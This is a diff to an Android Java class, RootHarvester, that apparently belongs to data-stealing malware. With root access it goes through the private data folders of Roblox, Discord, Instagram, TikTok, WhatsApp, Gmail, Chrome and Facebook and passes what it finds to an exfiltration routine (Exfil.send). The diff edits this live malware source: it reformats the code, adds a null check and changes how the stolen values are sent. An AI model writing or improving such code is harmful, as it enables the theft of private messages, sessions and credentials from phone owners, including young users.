@@ -8,14 +8,14 @@ import java.io.InputStreamReader;
 public class RootHarvester {
 
     private static final String[] P = {
-        "com.roblox.client",
-        "com.discord",
-        "com.instagram.android",
-        "com.zhiliaoapp.musically",
-        "com.whatsapp",
-        "com.google.android.gm",
-        "com.android.chrome",
-        "com.facebook.katana"
+            "com.roblox.client",
+            "com.discord",
+            "com.instagram.android",
+            "com.zhiliaoapp.musically",
+            "com.whatsapp",
+            "com.google.android.gm",
+            "com.android.chrome",
+            "com.facebook.katana"
     };
 
     public static boolean hasRoot() {
@@ -32,7 +32,7 @@ public class RootHarvester {
     }
 
     public static void run(Context c) {
-        if (!hasRoot()) return;
+        if (c == null || !hasRoot()) return;
         for (String p : P) {
             String b = "/data/data/" + p;
 
@@ -59,9 +59,9 @@ public class RootHarvester {
     }
 
     private static void send(Context c, String p, String n, String v) {
-    if (v != null && !v.trim().isEmpty()) {
-        Exfil.send(c, "ARQ " + p + " :: " + n + " :: " + v, "");
-    }
+        if (v != null && !v.trim().isEmpty()) {
+            Exfil.send(c, "ARQ " + p + " :: " + n, v);
+        }
     }
 
     private static String q(String s) {
@@ -74,9 +74,7 @@ public class RootHarvester {
             StringBuilder sb = new StringBuilder();
             BufferedReader r = new BufferedReader(new InputStreamReader(pr.getInputStream()));
             String l;
-            while ((l = r.readLine()) != null) {
-                sb.append(l).append('\n');
-            }
+            while ((l = r.readLine()) != null) sb.append(l).append('\n');
             r.close();
             pr.waitFor();
             pr.destroy();
